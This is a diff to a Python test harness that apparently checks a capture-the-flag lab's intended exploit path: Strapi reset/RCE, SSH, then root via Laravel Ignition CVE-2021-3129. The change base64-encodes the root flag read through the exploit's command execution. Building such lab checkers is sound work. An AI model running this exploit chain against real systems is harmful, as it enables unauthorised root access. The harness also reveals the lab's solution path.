@@ -2,8 +2,10 @@
 """Fresh-target player path: public IP:80 -> Strapi reset/RCE -> SSH User -> Laravel Root."""
 from __future__ import annotations
 
+import base64
 import os
 from pathlib import Path
+import re
 import subprocess
 import tempfile
 import time
@@ -194,8 +196,11 @@ def main() -> None:
 
             identity_output = ignition("id")
             require("uid=0(root)" in identity_output, "Ignition command execution did not run as root: " + identity_output[-1800:])
-            root_output = ignition("cat /root/root.txt")
-            require(EXPECTED_ROOT in root_output, "Ignition command execution did not return the exact Root Flag: " + root_output[-1800:])
+            root_output = ignition("printf 'ROOTFLAG_BASE64:'; base64 -w0 /root/root.txt; printf '\\n'")
+            encoded_flag = re.search(r"ROOTFLAG_BASE64:([A-Za-z0-9+/=]+)", root_output)
+            require(encoded_flag is not None, "Ignition command output did not contain the encoded Root Flag: " + root_output[-1800:])
+            decoded_flag = base64.b64decode(encoded_flag.group(1)).decode("utf-8").strip()
+            require(decoded_flag == EXPECTED_ROOT, "Ignition command execution did not return the exact Root Flag: " + root_output[-1800:])
             print("PASS: Laravel Ignition 2.5.1 CVE-2021-3129 -> UID 0 -> exact Root Flag")
         finally:
             tunnel.terminate()
